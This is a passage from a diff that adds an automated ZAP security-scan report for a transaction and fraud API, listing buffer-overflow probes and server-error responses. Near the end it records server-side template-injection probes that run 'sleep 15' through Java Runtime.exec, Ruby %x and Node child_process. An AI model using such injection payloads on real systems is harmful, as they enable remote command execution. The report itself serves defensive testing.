yYwbIUpZePsrEeuVrOIqCVOEBvCptLfuuNQFXxdlohFAbqmEtCqIJKexCHFmgvJPKhOlKbPGujsyQRRWFIibaKiByYKvfQlXtiqoXjKhNrtDNEqcwRHtVveKQSfKBxknZVJNlxvhHVJKvbgQrJZBmuUFgQWsPhaownkPlmFADVNqHePyfNldBumJ",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2167",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "clientId",
+							"attack": "DumJrhFSHeHFEvxhkMIRfOZjwKuNMNFsHGDCmWyHfLUEtIxNRCxxEmkSGrOOxsbOyLEqaRFfAbbvIIxwWlBMMnobSMkCbuPfXbhCmRvigqQyKUgnImRaknyTHDJwyCqLhqomPNYIghnOmbsBKwVcqmNHHSWKhLPDGnZLipFgjhyJpGvXgBCEQvQKMoEKSMtNBKEICDYASPZqPuCBePjLYhsqaVkQoHbaNBGWSsnmOXxBsfFjnoIXTYhupfqTtCkJmiwSTByNvFPEBMGGSqPuwHunlkwsIiLqasMAcGNamwItYPbVnEVvcEkDsjhoiQshmClEnhDYQGSQrqBAkqRpSqBhICHanheDgDYpjStvBOPijGMHFjNyKVjyBQOaGNGPqurGclMqmViyfkPccVdinTWYWqvVsmNDXZNdoiiIKMqKZqipQZZkJvlbDecxqLMwUFlXSrZBVbluSTnLPxdmjTJnvrAPpPxHLsXiwBwUDjYisFhUahbyPcnojBftgvXACdMVwJPHQPXnYSmvJwyaPeSSqGiJEjgqTfaPXuCqlURrKakXqCmFHgfmQbRBqKqBnKeMRbEVQyFDxQmTNDrNCmHEubduylqSYiApjPGZDeZsiJFiohnqaEKsosOPtaRAvEkbJSmSEnhmUWAjFuDOhFcJoTtQZLfSQOYrSXxkvPQEeHTnqtgdFFwZnaxqyJsmsLLxsvRPUZVUeTyJEQNAMGqrvAnQRnJOJGPbnoAFAbyDDhqBOMPnJbGDFXxrCWynVIOyWxvWGXiWUqSEmistIYfJeCYbyZVeMXJfNVZKypgCArSwEhaaGnCHogvCQfCVfTuGWNQxPUyvVRuuUETAgBVqnvZIBfNsritVuxxFEBsIkxCJTFnYDXDsRHxkHXkcalqnaJmSgjPEEvxoGkIcMrLgpwSKbOsWXeHDgURLGFYGTXwFfyqoYRiBCYDdFUdlJuQsNrQPBPEtXTCBVVjWHsWwQOFeBaEmDjsqpAhBCFTdCIPaXfgkxETLQnxpHKYInRpGrpQLLfGJsePwTyoTkGuAJlMkteTAdmqonDsPVEgYyOcgjUPycEVcDmjTdaxueoUssKTjdDcyUHAjQjwYxKZcHriYBKkCifKgbrYqcQvLHmhBlEVWKgTPeCeDiRhjgiatuUSnsaHKUTQvJWnwptSCCLPGserduJwlpxwnWtPKVMLwLhFNXoliiNarwmaguKHrcjJMLHspJFogabeDDPsNuTYNfVMSKCCpZdJFfSaphoUbsiIqqMikvRqKTlrnoBrFEOqfFNRgPFkeokounWZnRBdakUlLZfKqHSHdAgeqbkysnxggfKwxyRFKBNGuxXqXONNsvKUgJqcBAQQJLdIbxEJcrwyiwLgMjGyAZfsgHeLxfuHLPSLIPKOFsrdJGEqXFRkpBWDrsDpkgjGKfaLEkCDXBIfPOxieWbNdEekexmEcVwMoMeHnQtejVFBfpqlvDXWBlNxRwRPiIhmSvQMmHThFFJqPbReEVZAyZtVBIXvvfJujOPsUwAHIIDoeSDPnJZPsNyJHhilUxQHUTXZHagExnuiqTeoLWFivaCRijtbolXHIhEybTvEXMkvgEOrnmUoILPDVKqABAThZkWDFEkpIOxKxEakMwFYSYlcIUdPSVeQYxYUITwfAvvAqkasUQHvaZxeodNvmHoQCFpVcIYCrRpfnUkLhfRLFKGayvblJLCbefAuKOtMNwyOdroLvvYjPeNZHTkPhIRdEgdenJwBEwoxRMFrhUEgawxSxSbobrhIUJhwTvyuFdKAJbffIXrhqVlxEeapvVgWoeGGGSXtKNRqnLdBUGtOifOBKQXGiHlYhrWwsUxWixDXIFIDxQWiqElkhcaSoEokcfcOQqYJhFEyvyZyvGnCCCeJbtjCoNGtirhQImBjKdoLCBRbXNiPybNjaAxjVLXdSanGxiUKJQvApMsOBAvuhMpKnBdKcvyWtgkMcgUhGNUdIADYJGVTnUBILqecccYoQgLNNjvBTHwBALEohOQMcrLTVvcDvFoNESynvvRDckawbsGMbsBvEldGfGOCONMULFZcdbLXpNVnLfAoQDNtcExIobenYlNLb",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2177",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "date",
+							"attack": "axqQjuLXgvjboFcnUnFKlsbFAVepbDTTCKmAJqblwrInWyhhakCccWsXUbFLSCTsqQAikOCcbMlPMmEgpowbaOXTSvSbVDmHuGwqxKRNBvtSgXbxIdxKKTxsoqmsZlKDByNlAkEhPFCZObgaOhJIKRCNTYRCJvDohdJZiGMYbtbOEkcepRsIUJgMdYbVNtGAxbtdJkvLwGMyJIyuuvWqyxCwkOHJDIJoViYJUpUwbKAJgBqLcHhslVFvHuApTSSSZgIevEHuvScGaDdBZKAJjSaiZgMyepjeYWPOOGZfBNeEPOjGZAkaHOxuBYSjNxKcDHENEWbHFQLGHgeHCDkuZHhQdywxkJsRCZgmLqpJPURKZFPESIlFHxdDXcovfUNghFJqNjPfkkOkfWHDCQPjdfhJmpDkDUPVRcdApBPaFluiFahHaULagbfkpqGvmXdhwGWLcrsAoUrDUmCUcOnFgMKwoXrYTgsWtCcuJQsXSTtlWiyrmvYNxicEmNmgnuGhvfqFjtTUQtGiatfqjaVUvPygqtFWrUciXmERCXWeZMpujDpgiquRgNnxxXrZcWiwcLVeIUqKddPoeiIBcoOrhpAKtBNwGQVhrhMSdvKKPvOMaXFQPDUbsxEGisYLxbDNAZYlmYqucFLVGTNyspVmxDBSdTtWCHdqVTNswYEvhoStNatRklpxFARQiYZEkIXToZeBaNEWiaCJxbiXvoAiODDeiXsxBrAGKOaMvYYtioULsSSYopiDtoRwPmIrLpusXxSkbwipUbabCgcvCpqHNKsnvNAWJJtlAGRUWtxJEmErmlFLqHNrkjdXCTjYZPZhDWnDvGaKEZFsiAGpBnYeHTFqNuoTafhBAPFaBfGJdigXHYItyXsrHWwEDqbyEFeCybZdAHCMXTssOvrrkIXqJmBntgutJJApuVJpCpwfkxgCQYjuaoylCftHEPEaXXicIegBaLVTESZRvlobfpqpCVOiorymbAdbnFZeGaSRDgXDFHKXIEbVRNhVIKUFSUvsFxTmMbZaXSIHbPZiiqxNjoCrEHkCkurNLXmQGBvLFFHJfJdnQIemyWXXIZJSnxXflUYoNUeSsQmhVEcZYYEwJyhsoAqhwDUIAWheiFTWdKRQFUeluYAdMxpMQCiNfqJHlQnoSBNPxHONLnYwmDPRwBIgdBhfOpaklxfTPQeUENVmqYoXJLZRbOWJaWRqNatfPGORFRwvjyTwYSnwfOBNLllEYsRunrlJHkDSlRsgOAWCoGpQDyGWxYgjQuWsTvNDQpuVsHWNRNMmtVauLDYbycQFqkgKUnsCaHgovauOrWTEFymtcLnOuFeLsqfLQWdtjWrgMsFgBGYgIEdVAagpnGHbQIeQnkjOLLfINqFCmokTVtrDnHepWkaljekWetBeabWLiSHKrYMojBKnLgpYwNqHNsbcqqvYkZbkHUTaqGwEoWJuALDMydMLRCSVLONaGowLgLcvdMcYiudPYhLTfnLFFuMAHSGDZbaXogfQRPBKUPBnaLSajbiLBOHoJOTdFOXOrVdaVQgQlqHFskCPBUuNVgTRPMaIHAGYuNVLbYDDZImcWAkFbCitFBSXPwtvSLgnulCipcudYtYoENjxQfHgopdtONMubfTyLFLNTCjqGvqCFgsxxlkZlKgxBAZrCvmaIlxDyOymLXsGHlnKZOYYgsyUHbVoyDEdbIvBHAMXAVwsYEHrBpaRYfrfJPMWwnKTYRgisruGEwsGukWMGdolkEmIAkelqeQQXmsjTWfOlRFSmvBBCpnemvFjRDLGfRpPCxQpRtwCSQnXiaDXNQXVKYrTofcVVJYsMdNWKJpLENoDQBjHRrsQbhdMjFKbbeSoRZtRMYpmhZuMIgMgWlIuoXxVDQsKvTRnBPcEsncptkukUhDgRRpNYdZregFFHnIgJMcWolhmsNTTrmNCraTGRPhrtSpXKbRoThRFGhWANPZPcDjwWeiHLbUGBbYIFvaaaPqkJxWQbXDLjufuuFBNMbhywTxJIrdwZnUoqwRmxhWkkTLvxEyPMUUSuGoRFZJutPClcKuOMFonZkJxGwQjpFFdFPpHAtxqWyfTMNEUGuSNrkMi",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2179",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "status",
+							"attack": "YoQpPeCXePeRFybbSIpLtbcFWjxLhVrHySbQOnjZPLZIAIfxQetwMneNbJhkhLfdBRSvflPnSsshkSLfRQZvfFCvPhfnugCHKIXKraVAeuQboEEQbqAhScmOGAROmJERdpulFEcqBGFsrkiWoVJuXFiKIMRpTIirFpgRAIQpdbShAWcyMRvgxsQuXFKwIFAiCThGEtxuGukrWHZcllebFokaftCGyFwxhjoFfWBOyYVBJXDGIZqHKIefhuJUIjayWTPVESoZfIVKdeiFEsHfubkPwmanAWSrkIFdfLmtoqntePACZvbMjJjBstiQlNdrPhAvZQZulkcVasddouodyRBrRiEgqfAKTfAlZqWwqYwbkMSJTvBcKRMHeiPsNHhNsUXmCZrwbkBNeYOtUpAShgFbrxSeooDnuIHUFAAZtUoKFliFlRRLWWvjrNDtAymrmQXpgbpePmbaVWkmKmdmDwaKiyekJjThykKqlERQfdoCmeIxbwQcZSRaPuFCDPWRZrYrQBGUnZsPAMqJQpWSnZxaJEBwflZeGpMgGTnKGlfjjIVfQAMYiVvCKHBxaefxZIhdAqTDhgDqHijjJeAywIkBNBqxZJGxOGWHsqXcBGRynKsmOTXXsgCVCPbMFAdXAAgseGpOHhEfLvYIueTDUagudQLGXkboiqtjuvHcYruAQImSLrTQasqwDgoSOXoPoYaaSavXXxFAqlXxFrHKHHbKKrwmswvqrDODrQRhQLYGUrjJbdRXdJFDVNfsYLnlmMatoEwhStPaIsqACYOilGSrEAdsJfqesKGRoqLMdBTjmFOCmXZqREEErdgWnDUBnVNMExCTZIlIwWVGWqQPeeTXExTMYbDRXDCpGctBGjgQmAHqwwpAXSkyBOrejZYYxstsANJQySKMqpWkLLXgHAyFSqJjoJUcFDYiAlrFekZMfsqJALHiZlYayPAtUemBbrqSDVYYcvoHmZFlqOllTgkMoaYjFIKFAbddSXqCtspRCVRFFkwvhZneHYDWUDsdBQdCfoiWTwYBXxymaYlhGdCJrgIgMcpYXqhaZPVdIeBiwlcIZQmWFNZvsnglVhxQoCyEUqgaQIhpCpPAgoTkuYOLknDryIUYJJdXHIcEjwiAYUqqAHNiYDxSawiWEPsGxqkSKWldgbPvnquLoNiLZnDeZNCQhgncmmFoCVdOEYJHfxfCJGdNhWQhYoeQcHoNCYfUljhAuoXiNOtyfmVfFVoGsLvJDwkNMSqxCombRbeDKJsLmmvXmgttQAaHBkUAFdIGFcOqipFUyBioDMtZLcyConEtKCJEXHVqPsfXaXlMthZxXjkOIlVSlvSVSSntkZKWqlJOQvPFFwythAmCIRxRTYeArIhMPDCfUiOrhySfkHZOCCRhnxpIGroQOHXlbMJntYdIOVrrMaSVZjhfvsCLLdYNPnQVvMarYOQUwPwhVlrStwcwPiChkkhtvflBFNcWeujvitFbdHlvivUeQpvjHSjZeGFQdsRetUOlClqAUmlnPVvqWPuinoVdMbZtvBxMWvRFULTcaOPWKqMyWVUqKXdOBdpjlOhcRUNxJmtTtrLBsYGScLpOSeHpVvpMWfXxvYovbCMqEukeIKqVpZhkogoFLxweClTsuMHBKOPgfYouROiKVYCWuqYZeeZsMxXfYMOGJlIcXlMBmqRvDZbblPaZjrElApWsBmYwwbshVDTZIOLpkQJagBxSVXISuJttUaxtdmnedSmMNctqHNMHQHssDjuXZtckpFsImCddQDswSGssERHUOCQNCwDOWCBshIjDmXowXwMGHwHYgLfGVxEtBjZsGuOLOfBYWWptiqpaYjyprhoVlCHnPUxkvVHWmBRtDDLPJgXFsVTjgnrQsSUdDNmimljXAPxHCFIlEvjlKEtLrpWfWUtsYbmdOHipVhTjAsuQoHjrXBwsgZwUqpxoMHGYhuxVYbNdPHavaOBBfdXZIfkqqOFubnwcvbtcdrLuYvRqIxWyQNcanqfimdDZdfhnJqmnjYOfdvscIysLvuYQAljxPBLGaEQgyyRaqvdjmWkjnXvTkVaFPAZSpBuelfaiWshyusLyqUIEZBiIrOqC",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2173",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "type",
+							"attack": "tHVZFUqhDVpmRRKPoEIqMrDliNRtqNlLYwpUllCFDJsxICAHVEIRJTpdXnOAWolIRtJmPvjSclmtUQfiiAuYjmTrercdtJKEycUZMkuTsKcVGKfJjpfiiGOoyjKaYpEMsaUHCWTBgDIxWnLdFxkIaxrgixIflNnLWPDNhMBYawOddsRommxUeiiHtiYiUYumpVPslTZCnwYgdoEsjNmWlZFrPqkuqotDAcoGfLPPRRtVYSHVHfrcoxelbowxROHryvccrNFdLIBZAEHJERNySyLxPdUpgGCoBFOabVSlgipbeGTBkBTtDkxEOsGmPrnfnDUVhNKuDnmIBGIrkyZOqsSJHmfFwdftmhhFYEgCvGCssaUQQDQCjGMlhYTiXolbvkHyVkQoLbbgObqvVtuDMETYwJwQpkGBhDNbspRMgNIunnPfUnQUdJDnOFbqaVWGbVWDvOhbYdxScnaMOoudxAOYOpfReSFAphnIKmOimfOHHGICkvEIWPRSRlOMxgCmZFotboWEdoZmOJcJrpuArAFXFMlhYaWweFpRKQapafyloPyIUIfJiPOHgssQluDILDiLKereDfnLLZyYNrSGrNALlaXHLxnDhmPOjNdENAxCejCVSQGHwOJJiCfVVbVflkYrOvxfCSAYcVfUxyIpBXKJeFRmILcBhCIDAOjxIcicrrerrEiCiFOsvqInxbVGQeytjBnhCZiGIYmKoMpIRylLUEEHDTApeuHmbAtWVRhAcmnRuHkhHTlItbdHFlRIsoDHPhZJbgbeohnCuJBGiejvMmubaQAwCfYKaasrSGTtfmFVINXiKubKRIkLVlAEcvlOfujKsXkfbPkSiLUmfLaWrjNtCJXOENqjjAwkjBNaEqqUFwYpKsJqqptcOZYUNyHtXVuDpGkLymnthLwhFFOJWWYkcGuBVadLJRjMLqtViHngGkvtUmVLoOopOtkvgXnbHlkLVXIHokIRdwaVWsSwOqgUDtbjdtSSgMTZpGuUeQxDykBumNMlIJsnTltGXsgRWLlspBBIQoWYoqkMqWriMgEoejcNxDuxMUNqZxkiwMdlwCeiOsHVTolwmpBhJxTjKFjNVkSFhbnpCfXkrsXyUuFEjTKYsFbgVCBUpctDXKOvgJkNabcxNWOaXoYJhLqBRYwHWLfNvbMHoSHnosvgRwVukJdpfHalAVeYpocEVBTKuOGroGBjeZgHRGbiTZSotoxeJDPBvCnFKHPCVyviaeehoLJSmXKlybYVumAbxQrOphZetMMEsoPTJENlsdMYVIZsklBAwwNSUWqSCJbVyAVIVYgUCfOWxQcmajFZEkdVLcjQcmiwxNysRgPgVdTsGVifxenNSqWovUfEAvbcwQtYCqDmVaPBnMIiTpCcfcLIXatcNPmwEKVDCqtjoCSMbAtiHXkNWxQOypFIpmUfimEaMWsBAHSAoyHgmiGPfknsINkEYLQSyhfhNOIwaFCTIBawaqPnESpxPPLPZDZxJUpWWbBuHDAKIPJUhDDqEMqsBviPQtwgQXBqcnFXwPmVQLRwCaalZvUFODIRnsXcNDhPfNrDAMKuQXrMebmeacTYpZIGfLFVQEOYfEjLuvOWAbVWAYoMohIWZCFmwASqeRRfoJEDFJSArocFSpPewVgQRRBppRXRwlGOcBFeFlpncYuMjeUbRhvHOPnoEUKNJvkdJxOpFAonQSqXUCBMFOGSQgsCXlNRPaMbbrJkBDslBKkRhmDGTAlLmANMxeEhySlJLVGfUgIbqVSsocueUXGGtGBqhpwqYbOtnAlQPjGRbbpsNKqVCeYciNNoKcOOCbTjifjcuPsNgcHOmDXEknmZfbNOeATCSXMvSitYhtBTXAVjDMQWHGOUYmsnXttCGHBniAFiqqZnyrAMcwZHejJqEgoUwMhKePgBKGQPRSWCTwoJQvfxmSfIoDGxMYLSCyCQChKJpGWakQNgOHmQEarPlrxMOXQrjFoPTWptcrfExXbEkEUoTEoNuwCGSwGoCOxlGSbhXTMBFVrckkiwhbqAfcwAtJiUudXYYxNqOqXvdxtebFwIIqUyoRkawLsbkPPZLJdwkPubvDFpuZmXXNQrMfcf",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						}
+					],
+					"count": "17",
+					"systemic": false,
+					"solution": "<p>Rewrite the background program using proper return length checking. This will require a recompile of the background executable.</p>",
+					"otherinfo": "<p>Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error.</p>",
+					"reference": "<p>https://owasp.org/www-community/attacks/Buffer_overflow_attack</p>",
+					"cweid": "120",
+					"wascid": "7",
+					"sourceid": "3051"
+				},
+				{
+					"pluginid": "100000",
+					"alertRef": "100000",
+					"alert": "A Server Error response code was returned by the server",
+					"name": "A Server Error response code was returned by the server",
+					"riskcode": "1",
+					"confidence": "3",
+					"riskdesc": "Low (High)",
+					"desc": "<p>A response code of 500 was returned by the server.</p><p>This may indicate that the application is failing to handle unexpected input correctly.</p><p>Raised by the 'Alert on HTTP Response Code Error' script</p>",
+					"instances":[ 
+						{
+							"id": "2133",
+							"uri": "http://transaction-service:8080/api/v1/transactions/8ed62dd6-83f1-4445-8968-b554728e9a0f/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2137",
+							"uri": "http://transaction-service:8080/api/v1/transactions/client/zap-client-20260405201221/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/client\/zap-client-20260405201221\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "34",
+							"uri": "http://transaction-service:8080",
+							"nodeName": "http:\/\/transaction-service:8080",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2136",
+							"uri": "http://transaction-service:8080/",
+							"nodeName": "http:\/\/transaction-service:8080\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "26",
+							"uri": "http://transaction-service:8080/807499038291363011",
+							"nodeName": "http:\/\/transaction-service:8080\/807499038291363011",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "37",
+							"uri": "http://transaction-service:8080/api",
+							"nodeName": "http:\/\/transaction-service:8080\/api",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2139",
+							"uri": "http://transaction-service:8080/api/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "27",
+							"uri": "http://transaction-service:8080/api/7721749511303504059",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/7721749511303504059",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "41",
+							"uri": "http://transaction-service:8080/api/v1",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2141",
+							"uri": "http://transaction-service:8080/api/v1/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "28",
+							"uri": "http://transaction-service:8080/api/v1/5381890623243117378",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/5381890623243117378",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "43",
+							"uri": "http://transaction-service:8080/api/v1/fraud",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2143",
+							"uri": "http://transaction-service:8080/api/v1/fraud/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "29",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8919659013599556805",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8919659013599556805",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "47",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2145",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "30",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/2897907190255739589",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/2897907190255739589",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2453",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/actuator/health",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/actuator\/health",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2146",
+							"uri": "http://transaction-service:8080/api/v1/fraud/pending/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/pending\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2386",
+							"uri": "http://transaction-service:8080/api/v1/transactions?clientId=",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions (clientId)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2148",
+							"uri": "http://transaction-service:8080/api/v1/transactions/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2147",
+							"uri": "http://transaction-service:8080/api/v1/transactions/8ed62dd6-83f1-4445-8968-b554728e9a0f/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "56",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin?limit=http%3A%2F%2Fwww.google.com%2F&cursor=cursor",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin (cursor,limit)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2150",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "32",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/9008363777430401062",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/9008363777430401062",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "181",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=http%3A%2F%2Fwww.google.com%2F&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2149",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2152",
+							"uri": "http://transaction-service:8080/api/v1/transactions/agent/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/agent\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2156",
+							"uri": "http://transaction-service:8080/api/v1/transactions/client/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/client\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "33",
+							"uri": "http://transaction-service:8080/api/v1/transactions/client/1016727985227259236",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/client\/1016727985227259236",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "103",
+							"uri": "http://transaction-service:8080/api/v1/transactions/global-view?clientId=zap-client-20260405201221&type=type&dateFrom=http%3A%2F%2Fwww.google.com%2F&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/global-view (clientId,dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2154",
+							"uri": "http://transaction-service:8080/api/v1/transactions/global-view/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/global-view\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1898",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"#set($engine=\\\"\\\")\\n#set($proc=$engine.getClass().forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"sleep 15\\\"))\\n#set($null=$proc.waitFor())\\n${null}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1923",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"#{%x(sleep 15)}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1908",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"#{global.process.mainModule.require('child_process').execSync('sleep 15').toString()}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
